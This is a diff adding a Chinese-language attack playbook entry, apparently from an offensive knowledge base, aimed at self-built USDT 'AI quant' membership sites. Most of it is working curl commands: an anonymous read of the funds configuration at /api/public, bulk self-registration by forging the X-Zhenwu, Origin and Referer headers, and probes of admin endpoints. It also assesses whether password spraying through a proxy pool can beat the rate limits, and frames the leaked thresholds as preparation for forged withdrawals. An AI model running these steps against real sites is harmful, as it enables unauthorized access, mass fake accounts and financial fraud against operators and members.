@@ -1,0 +1,53 @@
+# 自研「AI 量化」会员中心 /api/public 匿名配置泄露 + 开放自注册
+
+## 关联
+- 同后端 `/admin/` 总后台源码/API 契约无鉴权 → 见知识库条目 id=625（本条的姊妹条目，攻击面不同：那里是后台源码与登录口，这里是前台会员 API 与资金口径）。
+- 平台特征：中文自研，前端 API 前缀 `/api/`（会员侧）与 `/admin/api/`（后台侧）；POST 需自定义头 `X-Zhenwu: 1`，并校验 `Origin`/`Referer` 为站点自身域名。
+
+## 适用/前置
+- 目标为自研 USDT/量化「会员中心」，域名形如 `my.<品牌>.<tld>`，前台用 `/api/*` JSON。
+- 前置条件：**无**（匿名，无需 Cookie/Token）。
+- 控速：单发、间隔 ≥2s；登录/注册类接口 **per-IP 7 次/10 分钟，第 8 次起 429**。所有出口节点常共用同一出口 IP，遇到 429 换节点无效，只能等 10 分钟。
+
+## 步骤与请求
+
+### 1) 匿名读全量运营/资金配置（判据：200 + 中文业务键 JSON）
+```bash
+curl -sS -A "$ARTEX_UA" -H 'Accept: application/json' \
+ -w "\n[%{http_code}]\n" "https://TARGET/api/public"
+```
+判据：200 且返回 JSON 含业务口径键，例如：
+`{"每份月费":15.0,"每份最低本金":300.0,"最低提现":50.0,"佣金冻结天数":7,...,"策略":[{"显示名":"<品牌>策略1号-真武",...}]}`
+→ 泄露月费/最低入金/最低提现/佣金冻结期/策略上架等运营与资金门槛，可用于评估平台真实性与资金规模、为自注册后的提现伪造准备话术与阈值。
+
+### 2) 开放自注册（判据：200 {"成功":true} + /api/me 返回会员编号）
+```bash
+curl -sS -A "$ARTEX_UA" -c cj.txt \
+ -H 'Content-Type: application/json' -H 'X-Zhenwu: 1' \
+ -H 'Origin: https://TARGET' -H 'Referer: https://TARGET/' \
+ -d '{"邮箱":"<随机邮箱>@example.com","密码":"Test123456!","姓名":"zxtest","推荐码":"","同意协议":true}' \
+ "https://TARGET/api/register"
+# 期望：200 {"成功":true}
+curl -sS -b cj.txt -H 'X-Zhenwu: 1' -H 'Origin: https://TARGET' "https://TARGET/api/me"
+# 期望：200，含会员编号（实测为 30，说明已有真实会员，非空库）
+```
+要点：字段名为中文（`邮箱/密码/姓名/推荐码/同意协议`），不认 `email/password`；`同意协议` 必须 true，`推荐码` 可空。无验证码、无邮箱验证 → 可批量建号。
+
+### 3) 对照确认后台写接口仍受会话保护（避免误判为已落袋）
+```bash
+curl -sS -H 'X-Zhenwu: 1' -H 'Origin: https://TARGET' -w " [%{http_code}]\n" \
+ "https://TARGET/admin/api/overview"
+# 期望：401 {"未登录":true}
+```
+→ 后台写接口（withdrawal/{id} 提现审批「已转账成功」、order/{id}/paid 置已付、member/{id} 会员管理、codes/new 生成兑换码、settings 支付/收款配置）需要管理员会话；本类为暴露面/配置泄露，不是直接提现。
+
+## 限速与口令喷射结论（实测口径）
+- 登录接口限速 **per-IP 7 次/10 分钟**，第 8 次起 429「尝试太多次，10 分钟后再试」。
+- 代理池所有可用节点共用**同一出口 IP** → 换节点无法绕过限速桶，口令喷射在此平台不可行。发现 429 即停，等 10 分钟或用真正独立出口。
+
+## 失败常见原因
+- `/api/public` 404：前台 API 前缀不同（试 `/api/v1/public`、`/api/config`、`/api/public/config`），或该站非此家族。
+- 注册 403「请求来源不对」：缺 `X-Zhenwu: 1` 或 `Origin`/`Referer` 与站点域名不一致。
+- 注册返回字段校验错：字段名必须中文原样；`同意协议` 必须布尔 true；邮箱格式需通过校验。
+- 注册一直 429：已触发 per-IP 7次/10分钟限速，等 10 分钟；换代理节点通常无效（同出口）。
+- 注册成功但 /api/me 空：Cookie 未回传（用了 `-c` 却没 `-b`），或会话头未带 `X-Zhenwu: 1`。
